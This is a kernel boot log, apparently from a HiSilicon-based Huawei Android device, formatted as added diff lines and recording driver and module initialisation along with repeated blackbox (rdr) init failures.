+[    0.000000s][pid:1,cpu6,swapper/0,6]fuse init (API version 7.26)
+[    0.000000s][pid:1,cpu6,swapper/0,7][I/DSM] client dsm_f2fs register success
+[    0.000000s][pid:1,cpu6,swapper/0,8]erofs: initializing erofs 1.1 (190701)
+[    0.000000s][pid:1,cpu6,swapper/0,9]erofs: successfully to initialize erofs
+[    0.000000s][pid:1,cpu1,swapper/0,0][kshield] kshield hook cha init start
+[    0.000000s][pid:1,cpu1,swapper/0,1][kshield] kshield hook spray init start
+[    0.000000s][pid:1,cpu1,swapper/0,2][kshield] kshield hook sock spray init start
+[    0.000000s][pid:1,cpu1,swapper/0,3][kshield] kshield hook init success
+[    0.000000s][pid:1,cpu4,swapper/0,5][Trace][kernel_stp_scanner][kernel_stp_scanner_register] kernel stp scanner init success at register
+[    0.000000s][pid:1,cpu4,swapper/0,6][Trace][kernel_stp_scanner][kernel_stp_scanner_register] kernel stp scanner list add node success
+[    0.000000s][pid:6,cpu4,kworker/u16:0,7][Trace][kernel_stp_module][kernel_stp_work_init] kernel stp work init
+[    0.000000s][pid:1,cpu0,swapper/0,8]sop initialized
+[    0.000000s][pid:6,cpu4,kworker/u16:0,9][Trace][kernel_stp_proc][kernel_stp_proc_init] g_proc_entry init success
+[    0.000000s][pid:6,cpu6,kworker/u16:0,0][Trace][kernel_stp_scanner][kernel_stp_scanner_init] kernel stp scanner has init success at register
+[    0.000000s][pid:6,cpu6,kworker/u16:0,1][Trace][kernel_stp_uploader][kernel_stp_uploader_init] kernel_stp_kobj_init ok!
+[    0.000000s][pid:6,cpu6,kworker/u16:0,2][Trace][kernel_stp_module][kernel_stp_work_init] kernel stp module init success
+[    0.000000s][pid:1,cpu6,swapper/0,3]Key type asymmetric registered
+[    0.000000s][pid:1,cpu6,swapper/0,4]Asymmetric key parser 'x509' registered
+[    0.000000s][pid:1,cpu6,swapper/0,5]Block layer SCSI generic (bsg) driver version 0.4 loaded (major 247)
+[    0.000000s][pid:1,cpu1,swapper/0,6]io scheduler noop registered
+[    0.000000s][pid:1,cpu1,swapper/0,7]io scheduler deadline registered
+[    0.000000s][pid:1,cpu1,swapper/0,8]io scheduler cfq registered (default)
+[    0.000000s][pid:1,cpu2,swapper/0,9]dpufb visitor id=0
+[    0.000000s][pid:1,cpu2,swapper/0,0][dpufb I]:hisi_share_mem_init: [shmmap] hisi_share_mem_init
+[    0.000000s][pid:1,cpu2,swapper/0,1][dpufb I]:hdcp_driver_init: [HDCP] Initializing
+[    0.000000s][pid:1,cpu2,swapper/0,2][dpufb I]:esm_hld_init: ESM HLD:  esm hld init Initializing
+[    0.000000s][pid:1,cpu2,swapper/0,3][dpufb I]:esm_hld_init: ESM HLD:  esm hld init Done
+[    0.000000s][pid:1,cpu2,swapper/0,4][dpufb I]:register_device_range: [HDCP] Registering device range 'esm'
+[    0.000000s][pid:1,cpu2,swapper/0,5][dpufb I]:register_device_range: [HDCP] Device range 'esm' has been registered
+[    0.000000s][pid:1,cpu2,swapper/0,6][dpufb I]:create_device_class: [HDCP] Creating class /sys/class/elliptic
+[    0.000000s][pid:1,cpu2,swapper/0,7][dpufb I]:create_device_class: [HDCP] The class /sys/class/elliptic has been created
+[    0.000000s][pid:1,cpu2,swapper/0,8][dpufb I]:create_device: [HDCP] Creating device 'esm'
+[    0.000000s][pid:1,cpu2,swapper/0,9][dpufb I]:create_device: [HDCP] Device 'esm' has been created
+[    0.000000s][pid:1,cpu2,swapper/0,0][dpufb I]:hdcp_driver_init: [HDCP] Done initializing the HLD driver
+[    0.000000s][pid:1,cpu2,swapper/0,1][LCD_KIT/E]lcd_kit_support: NOT FOUND device node!
+[    0.000000s][pid:1,cpu2,swapper/0,2][LCD_KIT/I]lcd_kit_init: not lcd_kit driver and return
+[    0.000000s][pid:1,cpu2,swapper/0,3]Initialize acm character device succeed!
+[    0.000000s][pid:1,cpu2,swapper/0,4]Initialize ACM moudule succeed!
+[    0.000000s][pid:14,cpu0,cpuhp/0,5]cacheinfo: Unable to detect cache hierarchy for CPU 0
+[    0.000000s][pid:1,cpu4,swapper/0,6]brd: module loaded
+[    0.000000s][pid:1,cpu4,swapper/0,7]loop: module loaded
+[    0.000000s][pid:1,cpu3,swapper/0,8]zram: Added device: zram0
+[    0.000000s][pid:1,cpu3,swapper/0,9][pmic_mntn]:
+[    0.000000s]===============[in spmi_pmic_mntn_init ]=============
+[    0.000000s][pid:1,cpu3,swapper/0,0]libphy: Fixed MDIO Bus: probed
+[    0.000000s][pid:1,cpu3,swapper/0,1]tun: Universal TUN/TAP device driver, 1.6
+[    0.000000s][pid:1,cpu3,swapper/0,2]PPP generic driver version 2.4.2
+[    0.000000s][pid:1,cpu3,swapper/0,3]PPP BSD Compression module registered
+[    0.000000s][pid:1,cpu3,swapper/0,4]PPP Deflate Compression module registered
+[    0.000000s][pid:1,cpu3,swapper/0,5]PPP MPPE Compression module registered
+[    0.000000s][pid:1,cpu3,swapper/0,6]NET: Registered protocol family 24
+[    0.000000s][pid:1,cpu3,swapper/0,7]PPTP driver version 0.8.5
+[    0.000000s][pid:1,cpu3,swapper/0,8]usbcore: registered new interface driver rtl8150
+[    0.000000s][pid:1,cpu3,swapper/0,9]usbcore: registered new interface driver r8152
+[    0.000000s][pid:1,cpu3,swapper/0,0]usbcore: registered new interface driver asix
+[    0.000000s][pid:1,cpu3,swapper/0,1]usbcore: registered new interface driver ax88179_178a
+[    0.000000s][pid:1,cpu3,swapper/0,2]usbcore: registered new interface driver cdc_ether
+[    0.000000s][pid:1,cpu3,swapper/0,3]usbcore: registered new interface driver cdc_eem
+[    0.000000s][pid:1,cpu3,swapper/0,4]usbcore: registered new interface driver dm9601
+[    0.000000s][pid:1,cpu3,swapper/0,5]usbcore: registered new interface driver sr9700
+[    0.000000s][pid:1,cpu3,swapper/0,6]usbcore: registered new interface driver CoreChips
+[    0.000000s][pid:1,cpu3,swapper/0,7]usbcore: registered new interface driver smsc75xx
+[    0.000000s][pid:1,cpu3,swapper/0,8]usbcore: registered new interface driver smsc95xx
+[    0.000000s][pid:1,cpu3,swapper/0,9]usbcore: registered new interface driver gl620a
+[    0.000000s][pid:1,cpu3,swapper/0,0]usbcore: registered new interface driver net1080
+[    0.000000s][pid:1,cpu3,swapper/0,1]usbcore: registered new interface driver plusb
+[    0.000000s][pid:1,cpu3,swapper/0,2]usbcore: registered new interface driver rndis_host
+[    0.000000s][pid:1,cpu3,swapper/0,3]usbcore: registered new interface driver cdc_subset
+[    0.000000s][pid:1,cpu3,swapper/0,4]usbcore: registered new interface driver zaurus
+[    0.000000s][pid:1,cpu3,swapper/0,5]usbcore: registered new interface driver cdc_ncm
+[    0.000000s][pid:1,cpu3,swapper/0,6]usbcore: registered new interface driver cdc_mbim
+[    0.000000s][pid:1,cpu3,swapper/0,7][USB3][usb3_31phy_module_init]get peri cfg node failed!
+[    0.000000s][pid:1,cpu3,swapper/0,8]ehci_hcd: USB 2.0 'Enhanced' Host Controller (EHCI) Driver
+[    0.000000s][pid:1,cpu3,swapper/0,9]ehci-pci: EHCI PCI platform driver
+[    0.000000s][pid:1,cpu3,swapper/0,0]usbcore: registered new interface driver cdc_wdm
+[    0.000000s][pid:1,cpu3,swapper/0,1]usbcore: registered new interface driver usb-storage
+[    0.000000s][pid:1,cpu3,swapper/0,2]usbcore: registered new interface driver usbserial
+[    0.000000s][pid:1,cpu3,swapper/0,3]usbcore: registered new interface driver usbserial_generic
+[    0.000000s][pid:1,cpu3,swapper/0,4]usbserial: USB Serial support registered for generic
+[    0.000000s][pid:1,cpu3,swapper/0,5]usbcore: registered new interface driver usb_ehset_test
+[    0.000000s][pid:1,cpu3,swapper/0,6]usbcore: registered new interface driver usbdfu
+[    0.000000s][pid:1,cpu4,swapper/0,7]mousedev: PS/2 mouse device common for all mice
+[    0.000000s][pid:1,cpu4,swapper/0,8]usbcore: registered new interface driver xpad
+[    0.000000s][pid:1,cpu4,swapper/0,9]usbcore: registered new interface driver usb_acecad
+[    0.000000s][pid:1,cpu4,swapper/0,0]usbcore: registered new interface driver aiptek
+[    0.000000s][pid:1,cpu4,swapper/0,1]usbcore: registered new interface driver gtco
+[    0.000000s][pid:1,cpu4,swapper/0,2]usbcore: registered new interface driver hanwang
+[    0.000000s][pid:1,cpu4,swapper/0,3]usbcore: registered new interface driver kbtab
+[    0.000000s][pid:1,cpu4,swapper/0,4]IR NEC protocol handler initialized
+[    0.000000s][pid:1,cpu4,swapper/0,5]IR RC5(x/sz) protocol handler initialized
+[    0.000000s][pid:1,cpu4,swapper/0,6]IR RC6 protocol handler initialized
+[    0.000000s][pid:1,cpu4,swapper/0,7]IR JVC protocol handler initialized
+[    0.000000s][pid:1,cpu4,swapper/0,8]IR Sony protocol handler initialized
+[    0.000000s][pid:1,cpu4,swapper/0,9]IR SANYO protocol handler initialized
+[    0.000000s][pid:1,cpu4,swapper/0,0]IR Sharp protocol handler initialized
+[    0.000000s][pid:1,cpu4,swapper/0,1]IR MCE Keyboard/mouse protocol handler initialized
+[    0.000000s][pid:1,cpu4,swapper/0,2]IR XMP protocol handler initialized
+[    0.000000s][pid:1,cpu4,swapper/0,3]usbcore: registered new interface driver uvcvideo
+[    0.000000s][pid:1,cpu4,swapper/0,4]USB Video Class driver (1.1.1)
+[    0.000000s][pid:1,cpu4,swapper/0,5][CAMERA]INFO: camera fs creat dev attr[thermal_meter0] OK
+[    0.000000s][pid:1,cpu4,swapper/0,6][CAMERA]INFO: camera fs creat dev attr[thermal_meter1] OK
+[    0.000000s][pid:1,cpu4,swapper/0,7][CAMERA]INFO: camera fs creat dev attr[thermal_meter2] OK
+[    0.000000s][pid:1,cpu4,swapper/0,8][CAMERA]INFO: camera ois creat dev attr[g_ois_check] OK
+[    0.000000s][pid:1,cpu4,swapper/0,9][CAMERA]INFO: camera fs creat dev attr[rear_frequency_node] OK
+[    0.000000s][pid:1,cpu4,swapper/0,0][CAMERA]INFO: camera fs creat dev attr[fore_frequency_node] OK
+[    0.000000s][pid:1,cpu4,swapper/0,1][CAMERA]INFO: camerafs_module_init end
+[    0.000000s][pid:1,cpu4,swapper/0,2][CAMERA]INFO: hw_lm3642_module_init erter
+[    0.000000s]
+[    0.000000s][pid:1,cpu4,swapper/0,3][CAMERA]INFO: hw_lm3644_module_init erter
+[    0.000000s]
+[    0.000000s][pid:1,cpu4,swapper/0,4][CAMERA]INFO: hw_mp3331_module_init erter
+[    0.000000s]
+[    0.000000s][pid:1,cpu4,swapper/0,5][CAMERA]INFO: hw_lm3642_ir_module_init enter
+[    0.000000s]
+[    0.000000s][pid:1,cpu4,swapper/0,6][CAMERA]INFO: hw_mp3331_ir_module_init enter
+[    0.000000s]
+[    0.000000s][pid:1,cpu4,swapper/0,7][CAMERA]INFO: hw_sy7804_module_init erter
+[    0.000000s]
+[    0.000000s][pid:1,cpu4,swapper/0,8][CAMERA]INFO: hw_lm3646_module_init erter
+[    0.000000s]
+[    0.000000s][pid:1,cpu4,swapper/0,9][CAMERA]INFO: hw_mp3336_module_init erter
+[    0.000000s][pid:1,cpu4,swapper/0,0][CAMERA]INFO: hw_aw3642_module_init erter
+[    0.000000s]
+[    0.000000s][pid:1,cpu4,swapper/0,1][CAMERA]INFO: hw_aw3642_front_module_init erter
+[    0.000000s]
+[    0.000000s][pid:1,cpu4,swapper/0,2][CAMERA]INFO: ncp6925_module_init enter.
+[    0.000000s]
+[    0.000000s][pid:1,cpu4,swapper/0,3][CAMERA]INFO: enter imx600hybrid_init_module
+[    0.000000s][pid:1,cpu4,swapper/0,4][CAMERA]INFO: Enter: ov9282_init_module
+[    0.000000s][pid:1,cpu4,swapper/0,5][CAMERA]INFO: Enter: ov9286_init_module
+[    0.000000s][pid:1,cpu4,swapper/0,6][CAMERA]INFO: Enter: imx580_init_module
+[    0.000000s][pid:1,cpu4,swapper/0,7][CAMERA]INFO: Enter: imx576_init_module
+[    0.000000s][pid:1,cpu4,swapper/0,8][CAMERA]INFO: Enter: imx616_init_module
+[    0.000000s][pid:1,cpu4,swapper/0,9][CAMERA]INFO: Enter: ov8856_init_module
+[    0.000000s][pid:1,cpu4,swapper/0,0][CAMERA]INFO: enter hisensor_init_module
+[    0.000000s][pid:1,cpu4,swapper/0,1][CAMERA]INFO: enter imx600imx351hybrid_init_module
+[    0.000000s][pid:1,cpu4,swapper/0,2][laser]ERROR: laser_module_init enter
+[    0.000000s]
+[    0.000000s][pid:1,cpu4,swapper/0,3][laser]INFO: laser_vi5300_module_init enter
+[    0.000000s]
+[    0.000000s][pid:1,cpu4,swapper/0,4][CAMERA]INFO: hjpeg_init_module enter
+[    0.000000s][pid:1,cpu4,swapper/0,5][coul_drv]ops dev_check is null
+[    0.000000s][pid:1,cpu4,swapper/0,6][coul_drv]coul_drv_init
+[    0.000000s][pid:1,cpu4,swapper/0,7][coul_test]coul_test_init
+[    0.000000s][pid:1,cpu4,swapper/0,8][hisi_scharger]hi6526_init:!
+[    0.000000s][pid:1,cpu4,swapper/0,9]TSENS early init not done!
+[    0.000000s][pid:1,cpu4,swapper/0,0]device-mapper: uevent: version 1.0.3
+[    0.000000s][pid:1,cpu4,swapper/0,1]device-mapper: ioctl: 4.37.0-ioctl (2017-09-20) initialised: dm-devel@redhat.com
+[    0.000000s][pid:1,cpu2,swapper/0,2]device-mapper: verity-avb: AVB error handler initialized with vbmeta device: 
+[    0.000000s][pid:1,cpu2,swapper/0,3][I/DSM] client dsm_dm_verity register success
+[    0.000000s][pid:1,cpu2,swapper/0,4]Bluetooth: HCI UART driver ver 2.3
+[    0.000000s][pid:1,cpu7,swapper/0,5]CPUidle arm64: idle_mask_init : get base node error.
+[    0.000000s][pid:1,cpu7,swapper/0,6]CPUidle arm64: pwron mask init err-19
+[    0.000000s][pid:1,cpu7,swapper/0,7]CPUidle arm64: fail to register cluster0 cpuidle drv.
+[    0.000000s][pid:1,cpu7,swapper/0,8]CPUidle arm64: fail to register cluster cpuidle drv.ret:-19
+[    0.000000s][pid:1,cpu7,swapper/0,9]Synopsys Designware Multimedia Card Interface Driver
+[    0.000000s][pid:1,cpu7,swapper/0,0]hidraw: raw HID events driver (C) Jiri Kosina
+[    0.000000s][pid:1,cpu4,swapper/0,1]usbcore: registered new interface driver usbhid
+[    0.000000s][pid:1,cpu4,swapper/0,2]usbhid: USB HID core driver
+[    0.000000s][pid:1,cpu4,swapper/0,3]ion_system_contig_heap_create: skip contig heap create.
+[    0.000000s][pid:1,cpu4,swapper/0,4]ion_add_cma_heaps: skip ion cma heap create.
+[    0.000000s][pid:1,cpu4,swapper/0,5]secsg: ion_tee_op: no trusted_core node, skipping secmem sessions
+[    0.000000s][pid:1,cpu4,swapper/0,6]ashmem: initialized
+[    0.000000s][pid:1,cpu4,swapper/0,7]lmkwp: lmkwp init sucess
+[    0.000000s][pid:1,cpu4,swapper/0,8]logger: created 128K log 'hwlog_exception'
+[    0.000000s][pid:1,cpu4,swapper/0,9]logger: created 64K log 'hwlog_jank'
+[    0.000000s][pid:1,cpu4,swapper/0,0]logger: created 256K log 'hwlog_dubai'
+[    0.000000s][pid:1,cpu4,swapper/0,1]logger: log_tag_misc_dev:hwlog_tag  register success
+[    0.000000s][pid:1,cpu4,swapper/0,2][I/reboot_wdt] reboot_wdt_module_init
+[    0.000000s][pid:1,cpu4,swapper/0,3]rcc init...
+[    0.000000s][pid:1,cpu4,swapper/0,4]rcc inited successfully
+[    0.000000s][pid:1,cpu4,swapper/0,5]exFAT: Version 1.3.0
+[    0.000000s][pid:1,cpu7,swapper/0,6]VENC_IFO:<834:venc_drv_mod_init>enter venc_drv_mod_init()
+[    0.000000s][pid:1,cpu7,swapper/0,7]VENC_IFO:<841:venc_drv_mod_init>success
+[    0.000000s][pid:1,cpu7,swapper/0,8]VENC_IFO:<847:venc_drv_mod_init>exit venc_drv_mod_init()
+[    0.000000s][pid:1,cpu7,swapper/0,9][I/monitor_handle] netlink_handle_init: netlink_handle_init success
+[    0.000000s][pid:1,cpu4,swapper/0,0][I/monitor_handle] netlink_handle_module_init:netlink_handle module inited:
+[    0.000000s][pid:176,cpu1,sock_destroy_th,1]sock_destroy_thread:start
+[    0.000000s][pid:1,cpu4,swapper/0,2]hwril: init
+[    0.000000s][pid:1,cpu1,swapper/0,3]vsim: init
+[    0.000000s][pid:1,cpu1,swapper/0,4]regist_vsim_tcc_timeout
+[    0.000000s][pid:1,cpu1,swapper/0,5]regist_vsim_tcc_timeout regist tee timeout cb ok
+[    0.000000s][pid:1,cpu1,swapper/0,6][I/chr_netlink] chr_netlink_init: success
+[    0.000000s][pid:1,cpu7,swapper/0,7]chr:web stat init success
+[    0.000000s][pid:1,cpu7,swapper/0,8]dpi_hw_hook_init success
+[    0.000000s][pid:1,cpu7,swapper/0,9]wifi_audio<INFO>[netlink_init:378]: netlink init
+[    0.000000s][pid:1,cpu7,swapper/0,0]wifi_audio<INFO>[netdev_notifier_event:74]: netdev notifier event 5
+[    0.000000s][pid:1,cpu7,swapper/0,1]wifi_audio<INFO>[netdev_notifier_event:74]: netdev notifier event 5
+[    0.000000s][pid:1,cpu7,swapper/0,2][E/THP] thp_register_dev: input null
+[    0.000000s][pid:1,cpu7,swapper/0,3][E/THP] touch_driver_module_init: register fail
+[    0.000000s][pid:1,cpu7,swapper/0,4][E/THP] thp_register_dev: input null
+[    0.000000s][pid:1,cpu7,swapper/0,5][E/THP] touch_driver_module_init: register fail
+[    0.000000s][pid:1,cpu7,swapper/0,6][I/THP] touch_driver_module_init: called
+[    0.000000s][pid:1,cpu7,swapper/0,7][E/THP] thp_register_dev: input null
+[    0.000000s][pid:1,cpu7,swapper/0,8][E/THP] touch_driver_module_init: register fail
+[    0.000000s][pid:1,cpu7,swapper/0,9][E/THP] thp_register_dev: input null
+[    0.000000s][pid:1,cpu7,swapper/0,0][E/THP] touch_driver_module_init: register fail
+[    0.000000s][pid:1,cpu7,swapper/0,1][I/THP] touch_driver_module_init in
+[    0.000000s][pid:1,cpu7,swapper/0,2][E/THP] thp_register_dev: input null
+[    0.000000s][pid:1,cpu7,swapper/0,3][E/THP] touch_driver_module_init: register fail
+[    0.000000s][pid:1,cpu7,swapper/0,4][I/THP] touch_driver_module_init: called
+[    0.000000s][pid:1,cpu7,swapper/0,5][E/THP] thp_register_dev: input null
+[    0.000000s][pid:1,cpu7,swapper/0,6][E/THP] touch_driver_module_init: register fail
+[    0.000000s][pid:1,cpu7,swapper/0,7][I/THP] touch_driver_module_init: called
+[    0.000000s][pid:1,cpu7,swapper/0,8][E/THP] thp_register_dev: input null
+[    0.000000s][pid:1,cpu7,swapper/0,9][E/THP] touch_driver_module_init: register fail
+[    0.000000s][pid:1,cpu7,swapper/0,0][I/THP] touch_driver_exit: called
+[    0.000000s][pid:1,cpu7,swapper/0,1][I/TS_KIT] huawei_ts, huawei_ts_module_init called here
+[    0.000000s][pid:1,cpu7,swapper/0,2][E/TS_KIT] get_ts_driver_type:can't find ts module node
+[    0.000000s][pid:1,cpu7,swapper/0,3][E/TS_KIT] can't find ts module node
+[    0.000000s][pid:1,cpu7,swapper/0,4][E/TS_KIT] get bus info failed :-22
+[    0.000000s][pid:1,cpu7,swapper/0,5][I/tp_color] ts_color_info_init ++
+[    0.000000s][pid:1,cpu7,swapper/0,6][I/tp_color] ts_color_info_init --
+[    0.000000s][pid:1,cpu7,swapper/0,7][I/TS_KIT]  synaptics_ts_module_init called here
+[    0.000000s][pid:1,cpu7,swapper/0,8][E/TS_KIT] huawei_ts, find_compatible_node huawei,ts_kit error
+[    0.000000s][pid:1,cpu7,swapper/0,9][I/TS_KIT] ts_module_init called here
+[    0.000000s][pid:1,cpu7,swapper/0,0][E/TS_KIT] huawei_ts, find_compatible_node huawei,ts_kit error
+[    0.000000s][pid:1,cpu7,swapper/0,1]voice_proxy_volte audio[I]:767: Audio:voice proxy volte init
+[    0.000000s][pid:1,cpu7,swapper/0,2]soundtrigger audio[I]:1318: in
+[    0.000000s][pid:1,cpu7,swapper/0,3][dfx_bootup_keypoint]:<bbox fail>value[91] is invalid
+[    0.000000s][pid:1,cpu1,swapper/0,4][blackbox]:rdr_hisiap_init init start
+[    0.000000s][pid:1,cpu1,swapper/0,5][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,6][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,7][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,8][blackbox]:<bbox fail>rdr_register_exception fail, ret = [0]
+[    0.000000s][pid:1,cpu1,swapper/0,9][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,0][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,1][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,2][blackbox]:<bbox fail>rdr_register_exception fail, ret = [0]
+[    0.000000s][pid:1,cpu1,swapper/0,3][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,4][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,5][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,6][blackbox]:<bbox fail>rdr_register_exception fail, ret = [0]
+[    0.000000s][pid:1,cpu1,swapper/0,7][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,8][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,9][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,0][blackbox]:<bbox fail>rdr_register_exception fail, ret = [0]
+[    0.000000s][pid:1,cpu1,swapper/0,1][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,2][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,3][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,4][blackbox]:<bbox fail>rdr_register_exception fail, ret = [0]
+[    0.000000s][pid:1,cpu1,swapper/0,5][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,6][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,7][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,8][blackbox]:<bbox fail>rdr_register_exception fail, ret = [0]
+[    0.000000s][pid:1,cpu1,swapper/0,9][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,0][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,1][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,2][blackbox]:<bbox fail>rdr_register_exception fail, ret = [0]
+[    0.000000s][pid:1,cpu1,swapper/0,3][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,4][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,5][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,6][blackbox]:<bbox fail>rdr_register_exception fail, ret = [0]
+[    0.000000s][pid:1,cpu1,swapper/0,7][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,8][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,9][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,0][blackbox]:<bbox fail>rdr_register_exception fail, ret = [0]
+[    0.000000s][pid:1,cpu1,swapper/0,1][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,2][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,3][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,4][blackbox]:<bbox fail>rdr_register_exception fail, ret = [0]
+[    0.000000s][pid:1,cpu1,swapper/0,5][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,6][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,7][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,8][blackbox]:<bbox fail>rdr_register_exception fail, ret = [0]
+[    0.000000s][pid:1,cpu1,swapper/0,9][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,0][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,1][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,2][blackbox]:<bbox fail>rdr_register_exception fail, ret = [0]
+[    0.000000s][pid:1,cpu1,swapper/0,3][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,4][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,5][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,6][blackbox]:<bbox fail>rdr_register_exception fail, ret = [0]
+[    0.000000s][pid:1,cpu1,swapper/0,7][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,8][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,9][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,0][blackbox]:<bbox fail>rdr_register_exception fail, ret = [0]
+[    0.000000s][pid:1,cpu1,swapper/0,1][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,2][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,3][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,4][blackbox]:<bbox fail>rdr_register_exception fail, ret = [0]
+[    0.000000s][pid:1,cpu1,swapper/0,5][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,6][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,7][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,8][blackbox]:<bbox fail>rdr_register_exception fail, ret = [0]
+[    0.000000s][pid:1,cpu1,swapper/0,9][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,0][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,1][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,2][blackbox]:<bbox fail>rdr_register_exception fail, ret = [0]
+[    0.000000s][pid:1,cpu1,swapper/0,3][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,4][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,5][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,6][blackbox]:<bbox fail>rdr_register_exception fail, ret = [0]
+[    0.000000s][pid:1,cpu1,swapper/0,7][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,8][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,9][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,0][blackbox]:<bbox fail>rdr_register_exception fail, ret = [0]
+[    0.000000s][pid:1,cpu1,swapper/0,1][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,2][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,3][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,4][blackbox]:<bbox fail>rdr_register_exception fail, ret = [0]
+[    0.000000s][pid:1,cpu1,swapper/0,5][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,6][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,7][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,8][blackbox]:<bbox fail>rdr_register_exception fail, ret = [0]
+[    0.000000s][pid:1,cpu1,swapper/0,9][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,0][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,1][blackbox]:<bbox fail>rdr init faild!
